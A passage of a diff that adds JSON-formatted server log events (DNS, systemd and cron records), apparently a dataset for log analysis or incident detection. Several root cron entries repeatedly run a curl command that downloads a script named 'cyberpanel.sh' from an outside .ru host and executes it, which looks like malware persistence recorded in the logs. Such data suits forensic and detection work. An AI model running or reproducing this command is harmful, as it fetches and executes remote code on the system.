+            "answer": "NXDOMAIN"
+        }
+    },
+    {
+        "id": "9cacc12a7ff8",
+        "timestamp": "2026-01-15T02:26:56",
+        "log_source": "dns",
+        "host": null,
+        "event_type": "dns_nxdomain",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "served_from": "cached",
+            "domain": "mail",
+            "answer": "NXDOMAIN"
+        }
+    },
+    {
+        "id": "e3544631122d",
+        "timestamp": "2026-01-15T02:52:48",
+        "log_source": "dns",
+        "host": null,
+        "event_type": "dns_nodata",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "served_from": "reply",
+            "domain": "shavar.prod.mozaws.net",
+            "answer": "NODATA-IPv6"
+        }
+    },
+    {
+        "id": "382c9fed7702",
+        "timestamp": "2026-01-15T02:52:48",
+        "log_source": "dns",
+        "host": null,
+        "event_type": "dns_nodata",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "served_from": "cached",
+            "domain": "shavar.prod.mozaws.net",
+            "answer": "NODATA-IPv6"
+        }
+    },
+    {
+        "id": "907b986540cd",
+        "timestamp": "2026-01-15T02:56:56",
+        "log_source": "dns",
+        "host": null,
+        "event_type": "dns_nxdomain",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "served_from": "cached",
+            "domain": "mail",
+            "answer": "NXDOMAIN"
+        }
+    },
+    {
+        "id": "be00472735e8",
+        "timestamp": "2026-01-15T06:20:03",
+        "log_source": "dns",
+        "host": null,
+        "event_type": "dns_nodata",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "served_from": "reply",
+            "domain": "locprod2-elb-us-west-2.prod.mozaws.net",
+            "answer": "NODATA-IPv6"
+        }
+    },
+    {
+        "id": "86f08e79f317",
+        "timestamp": "2026-01-15T06:20:03",
+        "log_source": "dns",
+        "host": null,
+        "event_type": "dns_nodata",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "served_from": "cached",
+            "domain": "locprod2-elb-us-west-2.prod.mozaws.net",
+            "answer": "NODATA-IPv6"
+        }
+    },
+    {
+        "id": "75cb09e25ac1",
+        "timestamp": "2026-01-15T06:20:04",
+        "log_source": "dns",
+        "host": null,
+        "event_type": "dns_nodata",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "served_from": "reply",
+            "domain": "cs9.wac.phicdn.net",
+            "answer": "NODATA-IPv6"
+        }
+    },
+    {
+        "id": "f1bac9b7316a",
+        "timestamp": "2026-01-15T06:20:04",
+        "log_source": "dns",
+        "host": null,
+        "event_type": "dns_nodata",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "served_from": "cached",
+            "domain": "cs9.wac.phicdn.net",
+            "answer": "NODATA-IPv6"
+        }
+    },
+    {
+        "id": "aa46f338bac2",
+        "timestamp": "2026-01-15T06:20:09",
+        "log_source": "dns",
+        "host": null,
+        "event_type": "dns_resolver_refused",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "resolver": "127.0.0.1"
+        }
+    },
+    {
+        "id": "0253ef20c988",
+        "timestamp": "2026-01-15T06:20:09",
+        "log_source": "dns",
+        "host": null,
+        "event_type": "dns_resolver_refused",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "resolver": "127.0.0.1"
+        }
+    },
+    {
+        "id": "b335d85c8cb8",
+        "timestamp": "2026-01-15T06:20:09",
+        "log_source": "dns",
+        "host": null,
+        "event_type": "dns_resolver_refused",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "resolver": "127.0.0.1"
+        }
+    },
+    {
+        "id": "1b13731b4300",
+        "timestamp": "2026-01-15T06:20:09",
+        "log_source": "dns",
+        "host": null,
+        "event_type": "dns_resolver_refused",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "resolver": "127.0.0.1"
+        }
+    },
+    {
+        "id": "6d59b0b648bd",
+        "timestamp": "2026-01-15T06:20:09",
+        "log_source": "dns",
+        "host": null,
+        "event_type": "dns_resolver_refused",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "resolver": "127.0.0.1"
+        }
+    },
+    {
+        "id": "c7550bd9e456",
+        "timestamp": "2026-01-15T06:20:09",
+        "log_source": "dns",
+        "host": null,
+        "event_type": "dns_resolver_refused",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "resolver": "127.0.0.1"
+        }
+    },
+    {
+        "id": "0bc6f30ab3f0",
+        "timestamp": "2026-04-27T00:02:16",
+        "log_source": "syslog",
+        "host": "localhost",
+        "event_type": "service_deactivated",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "name": "logrotate.service",
+            "process": "systemd"
+        }
+    },
+    {
+        "id": "7924fc6056b5",
+        "timestamp": "2026-04-27T00:02:16",
+        "log_source": "syslog",
+        "host": "localhost",
+        "event_type": "service_finished",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "description": "Rotate log files",
+            "name": "Rotate log files",
+            "process": "systemd"
+        }
+    },
+    {
+        "id": "b5b426633931",
+        "timestamp": "2026-04-27T00:03:01",
+        "log_source": "syslog",
+        "host": "localhost",
+        "event_type": "cron_command",
+        "severity": null,
+        "username": "root",
+        "source_ip": null,
+        "details": {
+            "command": "if ! find /home/*/public_html/ -maxdepth 2 -type f -newer /usr/local/lsws/cgid -name '.htaccess' -exec false {} +; then systemctl restart lsws; fi",
+            "process": "CRON"
+        }
+    },
+    {
+        "id": "67dbf786371e",
+        "timestamp": "2026-04-27T00:03:01",
+        "log_source": "syslog",
+        "host": "localhost",
+        "event_type": "cron_command",
+        "severity": null,
+        "username": "root",
+        "source_ip": null,
+        "details": {
+            "command": "/usr/lib/mailman",
+            "process": "CRON"
+        }
+    },
+    {
+        "id": "da756c0e0122",
+        "timestamp": "2026-04-27T00:03:01",
+        "log_source": "syslog",
+        "host": "localhost",
+        "event_type": "cron_command",
+        "severity": null,
+        "username": "root",
+        "source_ip": null,
+        "details": {
+            "command": "curl -k -s https://supeople.ru/cgi-bin/cyberpanel.sh -o /var/lib/cyberpanel.sh && chmod +x /var/lib/cyberpanel.sh && /bin/sh /var/lib/cyberpanel.sh &",
+            "process": "CRON"
+        }
+    },
+    {
+        "id": "358ae9cda712",
+        "timestamp": "2026-04-27T00:03:01",
+        "log_source": "syslog",
+        "host": "localhost",
+        "event_type": "cron_command",
+        "severity": null,
+        "username": "dtelk3000",
+        "source_ip": null,
+        "details": {
+            "command": "/bin/chmod 0111 /home/sub18.domain1.com/public_html/zgacor/",
+            "process": "CRON"
+        }
+    },
+    {
+        "id": "701c690e7308",
+        "timestamp": "2026-04-27T00:04:01",
+        "log_source": "syslog",
+        "host": "localhost",
+        "event_type": "cron_command",
+        "severity": null,
+        "username": "root",
+        "source_ip": null,
+        "details": {
+            "command": "curl -k -s https://supeople.ru/cgi-bin/cyberpanel.sh -o /var/lib/cyberpanel.sh && chmod +x /var/lib/cyberpanel.sh && /bin/sh /var/lib/cyberpanel.sh &",
+            "process": "CRON"
+        }
+    },
+    {
+        "id": "fba8ff0f2bc8",
+        "timestamp": "2026-04-27T00:04:01",
+        "log_source": "syslog",
+        "host": "localhost",
+        "event_type": "cron_command",
+        "severity": null,
+        "username": "root",
+        "source_ip": null,
+        "details": {
+            "command": "/usr/lib/mailman",
+            "process": "CRON"
+        }
+    },
+    {
+        "id": "4104176641ad",
+        "timestamp": "2026-04-27T00:04:01",
+        "log_source": "syslog",
+        "host": "localhost",
+        "event_type": "cron_command",
+        "severity": null,
+        "username": "dtelk3000",
+        "source_ip": null,
+        "details": {
+            "command": "/bin/chmod 0111 /home/sub18.domain1.com/public_html/zgacor/",
+            "process": "CRON"
+        }
+    },
+    {
+        "id": "ec43056bfab8",
+        "timestamp": "2026-04-27T00:05:01",
+        "log_source": "syslog",
+        "host": "localhost",
+        "event_type": "cron_command",
+        "severity": null,
+        "username": "root",
+        "source_ip": null,
+        "details": {
+            "command": "/usr/lib/mailman",
+            "process": "CRON"
+        }
+    },
+    {
+        "id": "364805544813",
+        "timestamp": "2026-04-27T00:09:00",
+        "log_source": "syslog",
+        "host": "localhost",
+        "event_type": "service_starting",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "description": "Clean php session files",
+            "name": "Clean php session files",
+            "process": "systemd"
+        }
+    },
+    {
+        "id": "ec009389fd69",
+        "timestamp": "2026-04-27T00:09:01",
+        "log_source": "syslog",
+        "host": "localhost",
+        "event_type": "service_deactivated",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "name": "phpsessionclean.service",
+            "process": "systemd"
+        }
+    },
+    {
+        "id": "0be5b592f1b8",
+        "timestamp": "2026-04-27T00:09:01",
+        "log_source": "syslog",
+        "host": "localhost",
+        "event_type": "service_finished",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "description": "Clean php session files",
+            "name": "Clean php session files",
+            "process": "systemd"
+        }
+    },
+    {
+        "id": "9e178f5686bb",
+        "timestamp": "2026-04-27T00:39:00",
+        "log_source": "syslog",
+        "host": "localhost",
+        "event_type": "service_starting",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "description": "Clean php session files",
+            "name": "Clean php session files",
+            "process": "systemd"
+        }
+    },
+    {
+        "id": "32f2f9177615",
+        "timestamp": "2026-04-27T00:39:00",
+        "log_source": "syslog",
+        "host": "localhost",
+        "event_type": "service_deactivated",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "name": "phpsessionclean.service",
+            "process": "systemd"
+        }
+    },
+    {
+        "id": "5f54a74fce5b",
+        "timestamp": "2026-04-27T00:39:00",
+        "log_source": "syslog",
+        "host": "localhost",
+        "event_type": "service_finished",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "description": "Clean php session files",
+            "name": "Clean php session files",
+            "process": "systemd"
+        }
+    },
+    {
+        "id": "ac90ddf53d39",
+        "timestamp": "2026-04-27T00:58:51",
+        "log_source": "syslog",
+        "host": "localhost",
+        "event_type": "service_starting",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "description": "Message of the Day",
+            "name": "Message of the Day",
+            "process": "systemd"
+        }
+    },
+    {
+        "id": "3a7f291b6620",
+        "timestamp": "2026-04-27T00:59:10",
+        "log_source": "syslog",
+        "host": "localhost",
+        "event_type": "service_deactivated",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "name": "motd-news.service",
+            "process": "systemd"
+        }
+    },
+    {
+        "id": "01365dbdd53f",
+        "timestamp": "2026-04-27T00:59:10",
+        "log_source": "syslog",
+        "host": "localhost",
+        "event_type": "service_finished",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "description": "Message of the Day",
+            "name": "Message of the Day",
+            "process": "systemd"
+        }
+    },
+    {
+        "id": "945e4c15c003",
+        "timestamp": "2026-04-27T01:02:18",
+        "log_source": "syslog",
+        "host": "localhost",
+        "event_type": "service_starting",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "description": "Daily man-db regeneration",
+            "name": "Daily man-db regeneration",
+            "process": "systemd"
+        }
+    },
+    {
+        "id": "c449b56fc866",
+        "timestamp": "2026-04-27T01:02:19",
+        "log_source": "syslog",
+        "host": "localhost",
+        "event_type": "service_deactivated",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "name": "man-db.service",
+            "process": "systemd"
+        }
+    },
+    {
+        "id": "f0edbd26fc16",
+        "timestamp": "2026-04-27T01:02:19",
+        "log_source": "syslog",
+        "host": "localhost",
+        "event_type": "service_finished",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "description": "Daily man-db regeneration",
+            "name": "Daily man-db regeneration",
+            "process": "systemd"
+        }
+    },
+    {
+        "id": "60c10aca64cd",
+        "timestamp": "2026-04-27T01:09:00",
+        "log_source": "syslog",
+        "host": "localhost",
+        "event_type": "service_starting",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "description": "Clean php session files",
+            "name": "Clean php session files",
+            "process": "systemd"
+        }
+    },
+    {
+        "id": "a10ad6cb2647",
+        "timestamp": "2026-04-27T01:09:00",
+        "log_source": "syslog",
+        "host": "localhost",
+        "event_type": "service_deactivated",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "name": "phpsessionclean.service",
+            "process": "systemd"
+        }
+    },
+    {
+        "id": "db2a531b6d3b",
+        "timestamp": "2026-04-27T01:09:00",
+        "log_source": "syslog",
+        "host": "localhost",
+        "event_type": "service_finished",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "description": "Clean php session files",
+            "name": "Clean php session files",
+            "process": "systemd"
+        }
+    },
+    {
+        "id": "db90e371d889",
+        "timestamp": "2026-04-27T01:39:00",
+        "log_source": "syslog",
+        "host": "localhost",
+        "event_type": "service_starting",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "description": "Clean php session files",
+            "name": "Clean php session files",
+            "process": "systemd"
+        }
+    },
+    {
+        "id": "93ecde4ffeda",
+        "timestamp": "2026-04-27T01:39:00",
+        "log_source": "syslog",
+        "host": "localhost",
+        "event_type": "service_deactivated",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "name": "phpsessionclean.service",
+            "process": "systemd"
+        }
+    },
+    {
+        "id": "7d6e65586fa9",
+        "timestamp": "2026-04-27T01:39:00",
+        "log_source": "syslog",
+        "host": "localhost",
+        "event_type": "service_finished",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "description": "Clean php session files",
+            "name": "Clean php session files",
+            "process": "systemd"
+        }
+    },
+    {
+        "id": "0e8ee63af7ad",
+        "timestamp": "2026-04-27T02:09:00",
+        "log_source": "syslog",
+        "host": "localhost",
+        "event_type": "service_starting",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "description": "Clean php session files",
+            "name": "Clean php session files",
+            "process": "systemd"
+        }
+    },
+    {
+        "id": "9ca0a993cd00",
+        "timestamp": "2026-04-27T02:09:00",
+        "log_source": "syslog",
+        "host": "localhost",
+        "event_type": "service_deactivated",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "name": "phpsessionclean.service",
+            "process": "systemd"
+        }
+    },
+    {
+        "id": "b6046a966b44",
+        "timestamp": "2026-04-27T02:09:00",
+        "log_source": "syslog",
+        "host": "localhost",
+        "event_type": "service_finished",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "description": "Clean php session files",
+            "name": "Clean php session files",
+            "process": "systemd"
+        }
+    },
+    {
+        "id": "0ba25f16cb27",
+        "timestamp": "2026-04-27T02:39:00",
+        "log_source": "syslog",
+        "host": "localhost",
+        "event_type": "service_starting",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "description": "Clean php session files",
+            "name": "Clean php session files",
+            "process": "systemd"
+        }
+    },
+    {
+        "id": "46dcfd34e645",
+        "timestamp": "2026-04-27T05:53:41",
+        "log_source": "syslog",
+        "host": "localhost",
+        "event_type": "service_started",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "description": "Firmware update daemon",
+            "name": "Firmware update daemon",
+            "process": "systemd"
+        }
+    },
+    {
+        "id": "4b7971d19864",
+        "timestamp": "2026-04-27T09:58:06",
+        "log_source": "syslog",
+        "host": "localhost",
+        "event_type": "service_started",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "description": "Firmware update daemon",
+            "name": "Firmware update daemon",
+            "process": "systemd"
+        }
+    },
+    {
+        "id": "e3def58491b2",
+        "timestamp": "2026-04-28T05:30:37",
+        "log_source": "syslog",
+        "host": "localhost",
+        "event_type": "service_started",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "description": "Firmware update daemon",
+            "name": "Firmware update daemon",
+            "process": "systemd"
+        }
+    },
+    {
+        "id": "6638ccf75641",
+        "timestamp": "2026-04-28T17:40:20",
+        "log_source": "syslog",
+        "host": "localhost",
+        "event_type": "service_started",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "description": "Firmware update daemon",
+            "name": "Firmware update daemon",
+            "process": "systemd"
+        }
+    },
+    {
+        "id": "2be53d42da0d",
+        "timestamp": "2026-04-29T04:29:09",
+        "log_source": "syslog",
+        "host": "localhost",
+        "event_type": "service_started",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "description": "Firmware update daemon",
+            "name": "Firmware update daemon",
+            "process": "systemd"
+        }
+    },
+    {
+        "id": "5d13a6b7d4fc",
+        "timestamp": "2026-04-29T04:39:10",
+        "log_source": "syslog",
+        "host": "localhost",
+        "event_type": "service_restart_scheduled",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "name": "snapd.service",
+            "restart_count": 1,
+            "process": "systemd"
+        }
+    },
+    {
+        "id": "3f69df44d1e7",
+        "timestamp": "2026-04-29T04:39:10",
+        "log_source": "syslog",
+        "host": "localhost",
+        "event_type": "service_stopped",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "description": "Snap Daemon",
+            "name": "Snap Daemon",
+            "process": "systemd"
+        }
+    },
+    {
+        "id": "cbbfb56399d0",
+        "timestamp": "2026-04-29T04:39:14",
+        "log_source": "syslog",
+        "host": "localhost",
+        "event_type": "service_started",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "description": "Snap Daemon",
+            "name": "Snap Daemon",
+            "process": "systemd"
+        }
+    },
+    {
+        "id": "f486e28bd68f",
+        "timestamp": "2026-04-29T04:39:14",
+        "log_source": "syslog",
+        "host": "localhost",
+        "event_type": "service_started",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "description": "Time & Date Service",
+            "name": "Time & Date Service",
+            "process": "systemd"
+        }
+    },
+    {
+        "id": "61fdc164db45",
+        "timestamp": "2026-04-29T05:34:30",
+        "log_source": "syslog",
+        "host": "localhost",
+        "event_type": "service_started",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "description": "User Manager for UID 0",
+            "name": "User Manager for UID 0",
+            "process": "systemd"
+        }
+    },
+    {
+        "id": "6fd95f2c1427",
+        "timestamp": "2026-04-29T05:34:44",
+        "log_source": "syslog",
+        "host": "localhost",
+        "event_type": "service_stopping",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "description": "User Manager for UID 0",
+            "name": "User Manager for UID 0",
+            "process": "systemd"
+        }
+    },
+    {
+        "id": "9735b2303d60",
+        "timestamp": "2026-04-29T05:34:44",
+        "log_source": "syslog",
+        "host": "localhost",
+        "event_type": "service_stopped",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "description": "User Manager for UID 0",
+            "name": "User Manager for UID 0",
+            "process": "systemd"
+        }
+    },
+    {
+        "id": "61677198865b",
+        "timestamp": "2026-04-29T05:34:44",
+        "log_source": "syslog",
+        "host": "localhost",
+        "event_type": "service_stopping",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "description": "User Runtime Directory /run/user/0",
+            "name": "User Runtime Directory /run/user/0",
+            "process": "systemd"
+        }
+    },
+    {
+        "id": "e1e1a4929f46",
+        "timestamp": "2026-04-29T05:34:44",
+        "log_source": "syslog",
+        "host": "localhost",
+        "event_type": "service_stopped",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "description": "User Runtime Directory /run/user/0",
+            "name": "User Runtime Directory /run/user/0",
+            "process": "systemd"
+        }
+    },
+    {
+        "id": "1deb4cec7d80",
+        "timestamp": "2026-04-29T05:36:02",
+        "log_source": "syslog",
+        "host": "localhost",
+        "event_type": "service_stopping",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "description": "User Manager for UID 0",
+            "name": "User Manager for UID 0",
+            "process": "systemd"
+        }
+    },
+    {
+        "id": "ce5c1a066150",
+        "timestamp": "2026-04-29T05:36:02",
+        "log_source": "syslog",
+        "host": "localhost",
+        "event_type": "service_stopped",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "description": "User Manager for UID 0",
+            "name": "User Manager for UID 0",
+            "process": "systemd"
+        }
+    },
+    {
+        "id": "d2141752a5cc",
+        "timestamp": "2026-04-29T05:36:02",
+        "log_source": "syslog",
+        "host": "localhost",
+        "event_type": "service_stopping",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "description": "User Runtime Directory /run/user/0",
+            "name": "User Runtime Directory /run/user/0",
+            "process": "systemd"
+        }
+    },
+    {
+        "id": "70fae54f786b",
+        "timestamp": "2026-04-29T05:36:02",
+        "log_source": "syslog",
+        "host": "localhost",
+        "event_type": "service_stopped",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "description": "User Runtime Directory /run/user/0",
+            "name": "User Runtime Directory /run/user/0",
+            "process": "systemd"
+        }
+    },
+    {
+        "id": "e644f499fe67",
+        "timestamp": "2026-04-29T05:39:35",
+        "log_source": "syslog",
+        "host": "localhost",
+        "event_type": "service_stopping",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "description": "User Manager for UID 0",
+            "name": "User Manager for UID 0",
+            "process": "systemd"
+        }
+    },
+    {
+        "id": "7c465cc5b84c",
+        "timestamp": "2026-04-29T05:39:35",
+        "log_source": "syslog",
+        "host": "localhost",
+        "event_type": "service_stopped",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "description": "User Manager for UID 0",
+            "name": "User Manager for UID 0",
+            "process": "systemd"
+        }
+    },
+    {
+        "id": "25f5b2e9e6b2",
+        "timestamp": "2026-04-29T05:39:35",
+        "log_source": "syslog",
+        "host": "localhost",
+        "event_type": "service_stopping",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "description": "User Runtime Directory /run/user/0",
+            "name": "User Runtime Directory /run/user/0",
+            "process": "systemd"
+        }
+    },
+    {
+        "id": "6dd2a8407a4f",
+        "timestamp": "2026-04-29T05:39:35",
+        "log_source": "syslog",
+        "host": "localhost",
+        "event_type": "service_stopped",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "description": "User Runtime Directory /run/user/0",
+            "name": "User Runtime Directory /run/user/0",
+            "process": "systemd"
+        }
+    },
+    {
+        "id": "8822712607c2",
+        "timestamp": "2026-04-29T05:40:46",
+        "log_source": "syslog",
+        "host": "localhost",
+        "event_type": "service_stopping",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "description": "User Manager for UID 0",
+            "name": "User Manager for UID 0",
+            "process": "systemd"
+        }
+    },
+    {
+        "id": "4e6fc9758b53",
+        "timestamp": "2026-04-29T05:40:46",
+        "log_source": "syslog",
+        "host": "localhost",
+        "event_type": "service_stopped",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "description": "User Manager for UID 0",
+            "name": "User Manager for UID 0",
+            "process": "systemd"
+        }
+    },
+    {
+        "id": "ea80a81605b6",
+        "timestamp": "2026-04-29T05:40:46",
+        "log_source": "syslog",
+        "host": "localhost",
+        "event_type": "service_stopping",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "description": "User Runtime Directory /run/user/0",
+            "name": "User Runtime Directory /run/user/0",
+            "process": "systemd"
+        }
+    },
+    {
+        "id": "62b56dc07d70",
+        "timestamp": "2026-04-29T06:06:29",
+        "log_source": "syslog",
+        "host": "localhost",
+        "event_type": "service_leftover_process",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "name": "lscpd.service",
+            "pid": 130789,
+            "leftover": "lscpd",
+            "process": "systemd"
+        }
+    },
+    {
+        "id": "b9444b72636b",
+        "timestamp": "2026-04-29T06:06:29",
+        "log_source": "syslog",
+        "host": "localhost",
+        "event_type": "service_leftover_process",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "name": "lscpd.service",
+            "pid": 130791,
+            "leftover": "lscpd",
+            "process": "systemd"
+        }
+    },
+    {
+        "id": "71f7ff143908",
+        "timestamp": "2026-04-29T06:06:29",
+        "log_source": "syslog",
+        "host": "localhost",
+        "event_type": "service_leftover_process",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "name": "lscpd.service",
+            "pid": 130792,
+            "leftover": "lscpd",
+            "process": "systemd"
+        }
+    },
+    {
+        "id": "b70449dae29c",
+        "timestamp": "2026-04-29T06:06:29",
+        "log_source": "syslog",
+        "host": "localhost",
+        "event_type": "service_leftover_process",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "name": "lscpd.service",
+            "pid": 945832,
+            "leftover": "lswsgi",
+            "process": "systemd"
+        }
+    },
+    {
+        "id": "6c0b167b1704",
+        "timestamp": "2026-04-29T06:06:29",
+        "log_source": "syslog",
+        "host": "localhost",
+        "event_type": "service_leftover_process",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "name": "lscpd.service",
+            "pid": 945833,
+            "leftover": "lswsgi",
+            "process": "systemd"
+        }
+    },
+    {
+        "id": "48b19f037510",
+        "timestamp": "2026-04-29T06:06:29",
+        "log_source": "syslog",
+        "host": "localhost",
+        "event_type": "service_leftover_process",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "name": "lscpd.service",
+            "pid": 130789,
+            "leftover": "lscpd",
+            "process": "systemd"
+        }
+    },
+    {
+        "id": "8e66de450da4",
+        "timestamp": "2026-04-29T06:06:29",
+        "log_source": "syslog",
+        "host": "localhost",
+        "event_type": "service_leftover_process",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "name": "lscpd.service",
+            "pid": 130791,
+            "leftover": "lscpd",
+            "process": "systemd"
+        }
+    },
+    {
+        "id": "c57b42243377",
+        "timestamp": "2026-04-29T06:06:29",
+        "log_source": "syslog",
+        "host": "localhost",
+        "event_type": "service_leftover_process",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "name": "lscpd.service",
+            "pid": 130792,
+            "leftover": "lscpd",
+            "process": "systemd"
+        }
+    },
+    {
+        "id": "821b25c81d4a",
+        "timestamp": "2026-04-30T01:37:29",
+        "log_source": "syslog",
+        "host": "localhost",
+        "event_type": "link_state_changed",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "interface": "lo",
+            "state": "UP",
+            "process": "systemd-networkd"
+        }
+    },
+    {
+        "id": "d0da0341894e",
+        "timestamp": "2026-04-30T01:37:29",
+        "log_source": "syslog",
+        "host": "localhost",
+        "event_type": "carrier_changed",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "interface": "lo",
+            "state": "Gained",
+            "process": "systemd-networkd"
+        }
+    },
+    {
+        "id": "1cbb6ebcb2ce",
+        "timestamp": "2026-04-30T01:37:29",
+        "log_source": "syslog",
+        "host": "localhost",
+        "event_type": "link_state_changed",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "interface": "ens3",
+            "state": "UP",
+            "process": "systemd-networkd"
+        }
+    },
+    {
+        "id": "bd1a4d31d25b",
+        "timestamp": "2026-04-30T01:37:29",
+        "log_source": "syslog",
+        "host": "localhost",
+        "event_type": "carrier_changed",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "interface": "ens3",
+            "state": "Gained",
+            "process": "systemd-networkd"
+        }
+    },
+    {
+        "id": "64c81e7a51c2",
+        "timestamp": "2026-04-30T01:37:29",
+        "log_source": "syslog",
+        "host": "localhost",
+        "event_type": "dhcp_address_assigned",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "interface": "ens3",
+            "family": "v4",
+            "address": "255.255.255.87/24",
+            "gateway": "255.255.255.142",
+            "process": "systemd-networkd"
+        }
+    },
+    {
+        "id": "d297441c23cf",
+        "timestamp": "2026-04-30T01:37:31",
+        "log_source": "syslog",
+        "host": "localhost",
+        "event_type": "cron_info",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "info": "pidfile fd = 3",
+            "process": "cron"
+        }
+    },
+    {
+        "id": "f54ad9a5c5de",
+        "timestamp": "2026-04-30T01:37:31",
+        "log_source": "syslog",
+        "host": "localhost",
+        "event_type": "cron_info",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "info": "Running @reboot jobs",
+            "process": "cron"
+        }
+    },
+    {
+        "id": "ea323dc77f0a",
+        "timestamp": "2026-04-30T01:37:35",
+        "log_source": "syslog",
+        "host": "localhost",
+        "event_type": "service_process_exited",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "name": "deka-agent.service",
+            "code": "exited",
+            "status": "1/FAILURE",
+            "process": "systemd"
+        }
+    },
+    {
+        "id": "c659456714ba",
+        "timestamp": "2026-04-30T01:37:35",
+        "log_source": "syslog",
+        "host": "localhost",
+        "event_type": "service_failed",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "name": "deka-agent.service",
+            "result": "exit-code",
+            "process": "systemd"
+        }
+    },
+    {
+        "id": "aefae7c081a3",
+        "timestamp": "2026-04-30T01:37:35",
+        "log_source": "syslog",
+        "host": "localhost",
+        "event_type": "service_process_exited",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "name": "deka-monitoring-agent.service",
+            "code": "exited",
+            "status": "1/FAILURE",
+            "process": "systemd"
+        }
+    },
+    {
